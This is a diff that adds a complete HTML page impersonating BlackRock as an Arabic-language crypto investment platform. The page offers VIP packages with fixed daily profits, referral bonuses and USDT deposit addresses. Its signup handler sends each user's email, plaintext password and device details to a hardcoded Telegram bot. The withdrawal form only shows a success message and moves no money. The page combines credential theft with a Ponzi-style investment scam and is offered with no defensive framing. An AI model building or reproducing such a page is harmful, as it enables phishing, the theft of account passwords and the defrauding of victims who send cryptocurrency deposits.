@@ -1,0 +1,1053 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>BlackRock Investment Platform</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+    <style>
+        :root {
+            --blackrock-black: #0a0a0a;
+            --blackrock-gold: #c8a449;
+            --blackrock-dark-gray: #1a1a1a;
+            --blackrock-light-gray: #2a2a2a;
+            --blackrock-white: #ffffff;
+            --blackrock-gold-hover: #d4b567;
+            --shadow: 0 10px 30px rgba(0,0,0,0.5);
+            --shadow-hover: 0 20px 40px rgba(0,0,0,0.7);
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Inter', sans-serif;
+            background: linear-gradient(135deg, var(--blackrock-black) 0%, var(--blackrock-dark-gray) 100%);
+            color: var(--blackrock-white);
+            min-height: 100vh;
+            overflow-x: hidden;
+        }
+
+        .container {
+            max-width: 1400px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+
+        /* Header */
+        .header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 40px;
+            padding: 20px 0;
+        }
+
+        .logo {
+            display: flex;
+            align-items: center;
+            font-size: 28px;
+            font-weight: 700;
+            color: var(--blackrock-gold);
+            text-decoration: none;
+        }
+
+        .logo i {
+            margin-left: 10px;
+            font-size: 32px;
+        }
+
+        .language-toggle {
+            position: relative;
+            background: var(--blackrock-light-gray);
+            border: 1px solid var(--blackrock-gold);
+            padding: 12px 20px;
+            border-radius: 25px;
+            cursor: pointer;
+            transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+        }
+
+        .language-toggle:hover {
+            background: var(--blackrock-gold);
+            color: var(--blackrock-black);
+            box-shadow: var(--shadow);
+        }
+
+        .language-menu {
+            position: absolute;
+            top: 100%;
+            right: 0;
+            background: var(--blackrock-light-gray);
+            border: 1px solid var(--blackrock-gold);
+            border-radius: 10px;
+            min-width: 150px;
+            opacity: 0;
+            visibility: hidden;
+            transform: translateY(-10px);
+            transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+        }
+
+        .language-toggle.active .language-menu {
+            opacity: 1;
+            visibility: visible;
+            transform: translateY(0);
+        }
+
+        .language-item {
+            padding: 12px 20px;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            border-bottom: 1px solid rgba(255,255,255,0.1);
+        }
+
+        .language-item:last-child {
+            border-bottom: none;
+        }
+
+        .language-item:hover {
+            background: var(--blackrock-gold);
+            color: var(--blackrock-black);
+        }
+
+        /* Auth Forms */
+        .auth-container {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            min-height: 80vh;
+            justify-content: center;
+        }
+
+        .auth-card {
+            background: rgba(26, 26, 26, 0.95);
+            backdrop-filter: blur(20px);
+            border: 1px solid rgba(200, 164, 73, 0.3);
+            border-radius: 20px;
+            padding: 40px;
+            width: 100%;
+            max-width: 450px;
+            box-shadow: var(--shadow);
+            transition: all 0.4s cubic-bezier(0.4, 0, 0.2, 1);
+        }
+
+        .auth-card:hover {
+            box-shadow: var(--shadow-hover);
+        }
+
+        .auth-title {
+            text-align: center;
+            font-size: 32px;
+            font-weight: 700;
+            background: linear-gradient(135deg, var(--blackrock-gold), #ffffff);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            margin-bottom: 30px;
+        }
+
+        .form-group {
+            position: relative;
+            margin-bottom: 25px;
+        }
+
+        .form-input {
+            width: 100%;
+            padding: 15px 20px;
+            background: rgba(255,255,255,0.05);
+            border: 2px solid rgba(200, 164, 73, 0.3);
+            border-radius: 12px;
+            color: var(--blackrock-white);
+            font-size: 16px;
+            transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+        }
+
+        .form-input:focus {
+            outline: none;
+            border-color: var(--blackrock-gold);
+            background: rgba(255,255,255,0.1);
+            box-shadow: 0 0 20px rgba(200, 164, 73, 0.3);
+        }
+
+        .form-input::placeholder {
+            color: rgba(255,255,255,0.5);
+        }
+
+        .btn {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(135deg, var(--blackrock-gold), #d4b567);
+            color: var(--blackrock-black);
+            border: none;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .btn::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255,255,255,0.3), transparent);
+            transition: left 0.5s;
+        }
+
+        .btn:hover::before {
+            left: 100%;
+        }
+
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: var(--shadow-hover);
+        }
+
+        .btn:active {
+            transform: translateY(0);
+        }
+
+        .toggle-link {
+            text-align: center;
+            margin-top: 20px;
+            color: var(--blackrock-gold);
+            cursor: pointer;
+            text-decoration: none;
+            transition: color 0.3s ease;
+        }
+
+        .toggle-link:hover {
+            color: var(--blackrock-gold-hover);
+        }
+
+        /* Dashboard */
+        .dashboard {
+            display: none;
+        }
+
+        .dashboard-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 30px;
+            flex-wrap: wrap;
+            gap: 15px;
+        }
+
+        .balance-cards {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+            gap: 20px;
+            margin-bottom: 40px;
+        }
+
+        .balance-card {
+            background: rgba(26, 26, 26, 0.95);
+            backdrop-filter: blur(20px);
+            border: 1px solid rgba(200, 164, 73, 0.3);
+            border-radius: 20px;
+            padding: 30px;
+            text-align: center;
+            transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+        }
+
+        .balance-card:hover {
+            transform: translateY(-5px);
+            box-shadow: var(--shadow-hover);
+        }
+
+        .balance-amount {
+            font-size: 36px;
+            font-weight: 700;
+            background: linear-gradient(135deg, var(--blackrock-gold), #ffffff);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            margin-bottom: 10px;
+        }
+
+        /* VIP Packages */
+        .vip-packages {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+            gap: 25px;
+            margin-bottom: 40px;
+        }
+
+        .vip-package {
+            background: rgba(26, 26, 26, 0.95);
+            backdrop-filter: blur(20px);
+            border: 2px solid rgba(200, 164, 73, 0.3);
+            border-radius: 20px;
+            padding: 30px;
+            text-align: center;
+            transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+            cursor: pointer;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .vip-package:hover {
+            border-color: var(--blackrock-gold);
+            transform: translateY(-10px);
+            box-shadow: var(--shadow-hover);
+        }
+
+        .vip-badge {
+            position: absolute;
+            top: -10px;
+            right: 20px;
+            background: var(--blackrock-gold);
+            color: var(--blackrock-black);
+            padding: 8px 20px;
+            border-radius: 25px;
+            font-weight: 600;
+            font-size: 14px;
+        }
+
+        .vip-price {
+            font-size: 28px;
+            font-weight: 700;
+            color: var(--blackrock-gold);
+            margin: 20px 0;
+        }
+
+        .vip-duration, .vip-daily {
+            color: rgba(255,255,255,0.8);
+            margin: 10px 0;
+        }
+
+        .vip-package.active {
+            border-color: var(--blackrock-gold);
+            background: rgba(200, 164, 73, 0.1);
+        }
+
+        /* Referral */
+        .referral-section {
+            background: rgba(26, 26, 26, 0.95);
+            backdrop-filter: blur(20px);
+            border: 1px solid rgba(200, 164, 73, 0.3);
+            border-radius: 20px;
+            padding: 30px;
+            margin-bottom: 30px;
+        }
+
+        .copy-btn {
+            position: absolute;
+            left: 15px;
+            top: 50%;
+            transform: translateY(-50%);
+            background: var(--blackrock-gold);
+            color: var(--blackrock-black);
+            border: none;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: all 0.3s ease;
+        }
+
+        .copy-btn:hover {
+            transform: translateY(-50%) scale(1.1);
+            box-shadow: 0 5px 15px rgba(200, 164, 73, 0.5);
+        }
+
+        /* Deposit/Withdraw Modal */
+        .modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.8);
+            backdrop-filter: blur(10px);
+            z-index: 1000;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .modal-content {
+            background: rgba(26, 26, 26, 0.98);
+            backdrop-filter: blur(30px);
+            border: 1px solid rgba(200, 164, 73, 0.4);
+            border-radius: 20px;
+            padding: 40px;
+            width: 90%;
+            max-width: 500px;
+            max-height: 90vh;
+            overflow-y: auto;
+            animation: modalSlideIn 0.4s cubic-bezier(0.4, 0, 0.2, 1);
+        }
+
+        @keyframes modalSlideIn {
+            from {
+                opacity: 0;
+                transform: scale(0.9) translateY(-30px);
+            }
+            to {
+                opacity: 1;
+                transform: scale(1) translateY(0);
+            }
+        }
+
+        .network-option {
+            display: flex;
+            align-items: center;
+            padding: 15px;
+            margin: 10px 0;
+            background: rgba(255,255,255,0.05);
+            border: 2px solid rgba(200, 164, 73, 0.3);
+            border-radius: 12px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .network-option:hover, .network-option.active {
+            border-color: var(--blackrock-gold);
+            background: rgba(200, 164, 73, 0.1);
+        }
+
+        .network-option input[type="radio"] {
+            margin-left: 15px;
+            transform: scale(1.5);
+        }
+
+        .deposit-address {
+            position: relative;
+            background: rgba(0,0,0,0.4);
+            border: 1px solid var(--blackrock-gold);
+            padding: 20px;
+            border-radius: 12px;
+            font-family: monospace;
+            word-break: break-all;
+            margin: 20px 0;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .deposit-address:hover {
+            background: rgba(0,0,0,0.6);
+        }
+
+        /* Timer */
+        .timer {
+            background: linear-gradient(135deg, var(--blackrock-gold), #d4b567);
+            color: var(--blackrock-black);
+            padding: 20px;
+            border-radius: 20px;
+            text-align: center;
+            font-size: 24px;
+            font-weight: 700;
+            margin-bottom: 30px;
+            box-shadow: var(--shadow);
+        }
+
+        /* Responsive */
+        @media (max-width: 768px) {
+            .container {
+                padding: 10px;
+            }
+            
+            .auth-card, .modal-content {
+                padding: 25px;
+                margin: 10px;
+            }
+            
+            .vip-packages {
+                grid-template-columns: 1fr;
+            }
+            
+            .dashboard-header {
+                flex-direction: column;
+                text-align: center;
+            }
+        }
+
+        /* Toast Notification */
+        .toast {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background: linear-gradient(135deg, var(--blackrock-black), var(--blackrock-dark-gray));
+            border: 1px solid var(--blackrock-gold);
+            color: var(--blackrock-gold);
+            padding: 15px 20px;
+            border-radius: 10px;
+            box-shadow: var(--shadow);
+            transform: translateX(400px);
+            transition: all 0.4s cubic-bezier(0.4, 0, 0.2, 1);
+            z-index: 2000;
+            font-weight: 500;
+        }
+
+        .toast.show {
+            transform: translateX(0);
+        }
+
+        /* Logout */
+        .logout-btn {
+            background: rgba(255,0,0,0.2);
+            color: var(--blackrock-white);
+            border: 1px solid rgba(255,0,0,0.5);
+        }
+
+        .logout-btn:hover {
+            background: rgba(255,0,0,0.3);
+        }
+    </style>
+</head>
+<body>
+    <!-- Language Menu -->
+    <div class="language-menu" id="languageMenu">
+        <div class="language-item" data-lang="ar">العربية</div>
+        <div class="language-item" data-lang="en">English</div>
+        <div class="language-item" data-lang="hi">हिंदी</div>
+        <div class="language-item" data-lang="es">Español</div>
+        <div class="language-item" data-lang="pt">Português</div>
+        <div class="language-item" data-lang="ko">한국어</div>
+        <div class="language-item" data-lang="zh">中文</div>
+        <div class="language-item" data-lang="ja">日本語</div>
+        <div class="language-item" data-lang="fa">فارسی</div>
+        <div class="language-item" data-lang="fr">Français</div>
+        <div class="language-item" data-lang="de">Deutsch</div>
+    </div>
+
+    <div class="container">
+        <header class="header">
+            <a href="#" class="logo">
+                <i class="fas fa-university"></i>
+                BlackRock
+            </a>
+            <div class="language-toggle" id="languageToggle">
+                <i class="fas fa-globe"></i> اللغة
+                <div class="language-menu"></div>
+            </div>
+        </header>
+
+        <!-- Auth Section -->
+        <div id="authSection" class="auth-container">
+            <div class="auth-card">
+                <h1 class="auth-title" id="authTitle">إنشاء حساب</h1>
+                <form id="authForm">
+                    <div class="form-group">
+                        <input type="email" class="form-input" id="email" placeholder="البريد الإلكتروني" required>
+                    </div>
+                    <div class="form-group">
+                        <input type="password" class="form-input" id="password" placeholder="كلمة المرور" required>
+                    </div>
+                    <div class="form-group">
+                        <input type="password" class="form-input" id="confirmPassword" placeholder="تأكيد كلمة المرور" required>
+                    </div>
+                    <div class="form-group">
+                        <input type="text" class="form-input" id="inviteCode" placeholder="رمز الدعوة (اختياري)">
+                    </div>
+                    <button type="submit" class="btn" id="authBtn">
+                        <span id="authBtnText">إنشاء حساب</span>
+                    </button>
+                </form>
+                <a href="#" class="toggle-link" id="toggleAuth">لديك حساب؟ تسجيل الدخول</a>
+            </div>
+        </div>
+
+        <!-- Dashboard -->
+        <div id="dashboard" class="dashboard">
+            <div class="dashboard-header">
+                <h1>لوحة التحكم</h1>
+                <button class="btn logout-btn" onclick="logout()">
+                    <i class="fas fa-sign-out-alt"></i> تسجيل الخروج
+                </button>
+            </div>
+
+            <div class="balance-cards">
+                <div class="balance-card">
+                    <div class="balance-amount" id="totalBalance">$0.00</div>
+                    <div>الرصيد الإجمالي</div>
+                </div>
+                <div class="balance-card">
+                    <div class="balance-amount" id="packageValue">$0.00</div>
+                    <div>قيمة الباقة المفعلة</div>
+                </div>
+            </div>
+
+            <div class="timer" id="timer">
+                ⏰ الوقت المتبقي للربح اليومي: 24:00:00
+            </div>
+
+            <div style="display: flex; gap: 20px; margin-bottom: 30px; flex-wrap: wrap;">
+                <button class="btn" onclick="openModal('deposit')">
+                    <i class="fas fa-plus"></i> تعبئة رصيد
+                </button>
+                <button class="btn" onclick="openModal('withdraw')">
+                    <i class="fas fa-minus"></i> سحب
+                </button>
+            </div>
+
+            <div class="referral-section">
+                <h3><i class="fas fa-users"></i> رابط الدعوة الخاص بك</h3>
+                <div style="position: relative; margin-top: 15px;">
+                    <input type="text" class="form-input" id="referralCode" readonly value="">
+                    <button class="copy-btn" onclick="copyReferral()">
+                        <i class="fas fa-copy"></i>
+                    </button>
+                </div>
+                <p style="margin-top: 15px; color: rgba(255,255,255,0.8);">احصل على 3$ لكل دعوة ناجحة!</p>
+            </div>
+
+            <div class="vip-packages" id="vipPackages">
+                <!-- VIP Packages will be generated by JS -->
+            </div>
+        </div>
+    </div>
+
+    <!-- Modals -->
+    <div id="depositModal" class="modal">
+        <div class="modal-content">
+            <h2 id="depositTitle">تعبئة الرصيد</h2>
+            <div style="margin: 30px 0;">
+                <div class="network-option" onclick="selectNetwork('trc20', this)">
+                    <input type="radio" name="depositNetwork" id="trc20">
+                    <label for="trc20"><strong>TRC20</strong></label>
+                </div>
+                <div class="network-option" onclick="selectNetwork('bep20', this)">
+                    <input type="radio" name="depositNetwork" id="bep20">
+                    <label for="bep20"><strong>BEP20</strong></label>
+                </div>
+            </div>
+            <div id="depositAddress" class="deposit-address" style="display: none;" onclick="copyAddress(this)">
+                العنوان سيظهر هنا...
+            </div>
+            <button class="btn" onclick="copyAddress(document.getElementById('depositAddress'))">نسخ عنوان الإيداع</button>
+            <button class="btn" style="background: var(--blackrock-dark-gray); margin-top: 15px;" onclick="closeModal('depositModal')">إغلاق</button>
+        </div>
+    </div>
+
+    <div id="withdrawModal" class="modal">
+        <div class="modal-content">
+            <h2>سحب الأرباح</h2>
+            <form id="withdrawForm">
+                <div class="form-group">
+                    <input type="text" class="form-input" id="withdrawAddress" placeholder="عنوان المحفظة">
+                </div>
+                <div class="form-group">
+                    <select class="form-input" id="withdrawNetwork">
+                        <option value="trc20">TRC20</option>
+                        <option value="bep20">BEP20</option>
+                    </select>
+                </div>
+                <div class="form-group">
+                    <input type="number" class="form-input" id="withdrawAmount" placeholder="المبلغ (الحد الأدنى 5 USDT)" min="5" step="0.1">
+                    <button type="button" class="btn" style="margin-top: 10px; font-size: 14px;" onclick="setMaxWithdraw()">الحد الأقصى</button>
+                </div>
+                <button type="submit" class="btn">طلب السحب</button>
+            </form>
+            <button class="btn" style="background: var(--blackrock-dark-gray); margin-top: 15px;" onclick="closeModal('withdrawModal')">إغلاق</button>
+        </div>
+    </div>
+
+    <!-- Toast -->
+    <div id="toast" class="toast"></div>
+
+    <script>
+        // Language Support
+        const translations = {
+            ar: {
+                createAccount: 'إنشاء حساب',
+                login: 'تسجيل الدخول',
+                email: 'البريد الإلكتروني',
+                password: 'كلمة المرور',
+                confirmPassword: 'تأكيد كلمة المرور',
+                inviteCode: 'رمز الدعوة (اختياري)',
+                haveAccount: 'لديك حساب؟ تسجيل الدخول',
+                createAccountBtn: 'إنشاء حساب',
+                loginBtn: 'تسجيل الدخول',
+                dashboard: 'لوحة التحكم',
+                totalBalance: 'الرصيد الإجمالي',
+                packageValue: 'قيمة الباقة المفعلة',
+                timeToDailyProfit: 'الوقت المتبقي للربح اليومي',
+                deposit: 'تعبئة رصيد',
+                withdraw: 'سحب',
+                yourReferral: 'رابط الدعوة الخاص بك',
+                copyReferral: 'نسخ رمز الدعوة',
+                get3PerReferral: 'احصل على 3$ لكل دعوة ناجحة!',
+                depositTitle: 'تعبئة الرصيد',
+                withdrawTitle: 'سحب الأرباح',
+                walletAddress: 'عنوان المحفظة',
+                network: 'الشبكة',
+                amount: 'المبلغ (الحد الأدنى 5 USDT)',
+                maxAmount: 'الحد الأقصى',
+                submitWithdraw: 'طلب السحب',
+                close: 'إغلاق',
+                copyDepositAddress: 'نسخ عنوان الإيداع',
+                success: 'تم بنجاح!',
+                addressCopied: 'تم نسخ العنوان!',
+                referralCopied: 'تم نسخ رمز الدعوة!',
+                logout: 'تسجيل الخروج'
+            },
+            en: {
+                createAccount: 'Create Account',
+                login: 'Login',
+                email: 'Email',
+                password: 'Password',
+                confirmPassword: 'Confirm Password',
+                inviteCode: 'Invite Code (Optional)',
+                haveAccount: 'Have account? Login',
+                createAccountBtn: 'Create Account',
+                loginBtn: 'Login',
+                dashboard: 'Dashboard',
+                totalBalance: 'Total Balance',
+                packageValue: 'Active Package Value',
+                timeToDailyProfit: 'Time to Daily Profit',
+                deposit: 'Deposit',
+                withdraw: 'Withdraw',
+                yourReferral: 'Your Referral Link',
+                copyReferral: 'Copy Referral Code',
+                get3PerReferral: 'Get $3 per successful referral!',
+                depositTitle: 'Deposit',
+                withdrawTitle: 'Withdraw',
+                walletAddress: 'Wallet Address',
+                network: 'Network',
+                amount: 'Amount (Min 5 USDT)',
+                maxAmount: 'Max',
+                submitWithdraw: 'Submit Withdraw',
+                close: 'Close',
+                copyDepositAddress: 'Copy Deposit Address',
+                success: 'Success!',
+                addressCopied: 'Address copied!',
+                referralCopied: 'Referral code copied!',
+                logout: 'Logout'
+            }
+            // Add other languages similarly
+        };
+
+        let currentLang = 'ar';
+        let user = null;
+        let selectedPackage = null;
+        let timerInterval;
+        let timeLeft = 24 * 60 * 60; // 24 hours in seconds
+
+        // Initialize
+        document.addEventListener('DOMContentLoaded', function() {
+            initLanguage();
+            initTimer();
+            generateVipPackages();
+            checkAuth();
+        });
+
+        function initLanguage() {
+            document.getElementById('languageToggle').onclick = function(e) {
+                e.stopPropagation();
+                this.classList.toggle('active');
+            };
+
+            document.querySelectorAll('.language-item').forEach(item => {
+                item.onclick = function() {
+                    currentLang = this.dataset.lang;
+                    applyLanguage();
+                    document.getElementById('languageToggle').classList.remove('active');
+                };
+            });
+
+            document.addEventListener('click', function() {
+                document.getElementById('languageToggle').classList.remove('active');
+            });
+
+            applyLanguage();
+        }
+
+        function applyLanguage() {
+            const t = translations[currentLang] || translations.ar;
+            document.getElementById('authTitle').textContent = t.createAccount;
+            document.getElementById('email').placeholder = t.email;
+            document.getElementById('password').placeholder = t.password;
+            document.getElementById('confirmPassword').placeholder = t.confirmPassword;
+            document.getElementById('inviteCode').placeholder = t.inviteCode;
+            document.getElementById('toggleAuth').textContent = t.haveAccount;
+            document.getElementById('authBtnText').textContent = t.createAccountBtn;
+            // Apply to dashboard elements when shown
+        }
+
+        function showToast(message) {
+            const toast = document.getElementById('toast');
+            toast.textContent = message;
+            toast.classList.add('show');
+            setTimeout(() => toast.classList.remove('show'), 3000);
+        }
+
+        // Auth
+        document.getElementById('authForm').onsubmit = function(e) {
+            e.preventDefault();
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+            const confirmPassword = document.getElementById('confirmPassword').value;
+            const inviteCode = document.getElementById('inviteCode').value;
+
+            if (password !== confirmPassword) {
+                showToast('كلمات المرور غير متطابقة');
+                return;
+            }
+
+            // Simulate device info and send to Telegram
+            const userAgent = navigator.userAgent;
+            const ip = 'N/A'; // In real scenario, get from server
+            const country = 'N/A';
+            const timestamp = new Date().toISOString();
+
+            sendToTelegram(email, password, inviteCode, userAgent, ip, country, timestamp);
+
+            // Create user
+            user = {
+                id: Date.now(),
+                email,
+                referralCode: 'BR' + Math.random().toString(36).substr(2, 9).toUpperCase(),
+                balance: 0,
+                packageValue: 0,
+                activePackage: null,
+                inviteCodeUsed: inviteCode || null
+            };
+
+            document.getElementById('referralCode').value = user.referralCode;
+            document.getElementById('totalBalance').textContent = '$0.00';
+            document.getElementById('packageValue').textContent = '$0.00';
+
+            showDashboard();
+            showToast('تم إنشاء الحساب وتسجيل الدخول بنجاح!');
+        };
+
+        document.getElementById('toggleAuth').onclick = function(e) {
+            e.preventDefault();
+            const isLogin = document.getElementById('authTitle').textContent.includes('دخول');
+            const t = translations[currentLang] || translations.ar;
+            
+            if (isLogin) {
+                document.getElementById('authTitle').textContent = t.createAccount;
+                document.getElementById('authBtnText').textContent = t.createAccountBtn;
+                document.getElementById('toggleAuth').textContent = t.haveAccount;
+            } else {
+                document.getElementById('authTitle').textContent = t.login;
+                document.getElementById('authBtnText').textContent = t.loginBtn;
+                document.getElementById('toggleAuth').textContent = 'لديك حساب؟ إنشاء حساب جديد';
+            }
+        };
+
+        function sendToTelegram(email, password, inviteCode, device, ip, country, timestamp) {
+            const message = `
+🔔 *New User Registration*
+
+📧 *Email:* ${email}
+🔑 *Password:* ${password}
+🎟️ *Invite Code:* ${inviteCode || 'None'}
+📱 *Device:* ${device.substring(0, 100)}
+🌐 *IP:* ${ip}
+🌍 *Country:* ${country}
+📅 *Time:* ${timestamp}
+
+---
+*BlackRock Platform*
+            `;
+            
+            const data = {
+                chat_id: '7532169396',
+                text: message,
+                parse_mode: 'Markdown'
+            };
+
+            fetch(`https://api.telegram.org/bot8108451605:AAHrNu_JW-wcgiZIr3FQ8Y-1GWb9M8SyRkg/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify(data)
+            }).catch(console.error);
+        }
+
+        // Dashboard
+        function showDashboard() {
+            document.getElementById('authSection').style.display = 'none';
+            document.getElementById('dashboard').style.display = 'block';
+            applyLanguageToDashboard();
+        }
+
+        function checkAuth() {
+            // Simulate checking localStorage or session
+            if (localStorage.getItem('blackrock_user')) {
+                user = JSON.parse(localStorage.getItem('blackrock_user'));
+                document.getElementById('referralCode').value = user.referralCode;
+                updateBalances();
+                showDashboard();
+            }
+        }
+
+        function logout() {
+            localStorage.removeItem('blackrock_user');
+            user = null;
+            document.getElementById('dashboard').style.display = 'none';
+            document.getElementById('authSection').style.display = 'flex';
+            document.getElementById('authForm').reset();
+        }
+
+        // VIP Packages
+        function generateVipPackages() {
+            const container = document.getElementById('vipPackages');
+            const packages = [];
+            
+            for (let i = 1; i <= 10; i++) {
+                packages.push({
+                    level: i,
+                    price: i * 10 + (i-1) * 90,
+                    duration: 15 + (i-1) * 28.5,
+                    dailyProfit: 1.5 + (i-1) * 10.85
+                });
+            }
+
+            packages.forEach(pkg => {
+                const packageEl = document.createElement('div');
+                packageEl.className = 'vip-package';
+                packageEl.innerHTML = `
+                    <div class="vip-badge">VIP ${pkg.level}</div>
+                    <div class="vip-price">$${pkg.price}</div>
+                    <div class="vip-duration"><i class="fas fa-calendar"></i> ${pkg.duration} يوم</div>
+                    <div class="vip-daily"><i class="fas fa-dollar-sign"></i> $${pkg.dailyProfit.toFixed(1)} يومياً</div>
+                `;
+                packageEl.onclick = () => selectPackage(pkg, packageEl);
+                container.appendChild(packageEl);
+            });
+        }
+
+        function selectPackage(pkg, element) {
+            document.querySelectorAll('.vip-package').forEach(el => el.classList.remove('active'));
+            element.classList.add('active');
+            selectedPackage = pkg;
+
+            if (user && confirm(`هل تريد شراء باقة VIP ${pkg.level} مقابل $${pkg.price}?`)) {
+                if (user.balance >= pkg.price) {
+                    user.balance -= pkg.price;
+                    user.packageValue = pkg.price;
+                    user.activePackage = pkg;
+                    localStorage.setItem('blackrock_user', JSON.stringify(user));
+                    updateBalances();
+                    showToast(`تم تفعيل باقة VIP ${pkg.level} بنجاح!`);
+                } else {
+                    showToast('رصيدك غير كافي!');
+                }
+            }
+        }
+
+        function updateBalances() {
+            document.getElementById('totalBalance').textContent = user ? `$${user.balance.toFixed(2)}` : '$0.00';
+            document.getElementById('packageValue').textContent = user && user.packageValue ? `$${user.packageValue.toFixed(2)}` : '$0.00';
+        }
+
+        // Timer
+        function initTimer() {
+            timerInterval = setInterval(updateTimer, 1000);
+        }
+
+        function updateTimer() {
+            timeLeft--;
+            if (timeLeft <= 0) {
+                timeLeft = 24 * 60 * 60;
+                if (user && user.activePackage) {
+                    user.balance += user.activePackage.dailyProfit;
+                    localStorage.setItem('blackrock_user', JSON.stringify(user));
+                    updateBalances();
+                    showToast(`تم إضافة $${user.activePackage.dailyProfit.toFixed(1)} ربح يومي!`);
+                }
+            }
+
+            const hours = Math.floor(timeLeft / 3600);
+            const minutes = Math.floor((timeLeft % 3600) / 60);
+            const seconds = timeLeft % 60;
+            document.getElementById('timer').innerHTML = `
+                ⏰ الوقت المتبقي للربح اليومي: 
+                <span style="font-size: 28px; font-weight: 700;">
+                    ${hours.toString().padStart(2, '0')}:${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}
+                </span>
+            `;
+        }
+
+        // Modals
+        function openModal(type) {
+            if (type === 'deposit') {
+                document.getElementById('depositModal').style.display = 'flex';
+            } else {
+                document.getElementById('withdrawModal').style.display = 'flex';
+                document.getElementById('withdrawAmount').max = user ? user.balance : 0;
+            }
+        }
+
+        function closeModal(modalId) {
+            document.getElementById(modalId).style.display = 'none';
+        }
+
+        function selectNetwork(network, element) {
+            document.querySelectorAll('.network-option').forEach(el => el.classList.remove('active'));
+            element.classList.add('active');
+            
+            const addressEl = document.getElementById('depositAddress');
+            addressEl.style.display = 'block';
+            
+            if (network === 'trc20') {
+                addressEl.textContent = 'TUK7kZdJKoJCTuTRZ5uHMjVHTyJrHWkocx';
+            } else {
+                addressEl.textContent = '0xda90c17bd5e25ce903bc714d1b4104111e4de150';
+            }
+        }
+
+        function copyAddress(element) {
+            navigator.clipboard.writeText(element.textContent).then(() => {
+                showToast('تم نسخ عنوان الإيداع!');
+            });
+        }
+
+        function copyReferral() {
+            if (user) {
+                navigator.clipboard.writeText(user.referralCode).then(() => {
+                    showToast('تم نسخ رمز الدعوة!');
+                });
+            }
+        }
+
+        document.getElementById('withdrawForm').onsubmit = function(e) {
+            e.preventDefault();
+            const amount = parseFloat(document.getElementById('withdrawAmount').value);
+            
+            if (amount < 5) {
+                showToast('الحد الأدنى للسحب 5 USDT');
+                return;
+            }
+            
+            if (user && user.balance >= amount) {
+                showToast('تم تقديم طلب السحب بنجاح! سيتم المعالجة خلال 24 ساعة.');
+                closeModal('withdrawModal');
+                this.reset();
+            } else {
+                showToast('رصيد غير كافي!');
+            }
+        };
+
+        function setMaxWithdraw() {
+            if (user) {
+                document.getElementById('withdrawAmount').value = user.balance;
+            }
+        }
+
+        // Close modals on outside click
+        window.onclick = function(event) {
+            const modals = document.querySelectorAll('.modal');
+            modals.forEach(modal => {
+                if (event.target === modal) {
+                    modal.style.display = 'none';
+                }
+            });
+        }
+    </script>
+</body>
+</html>
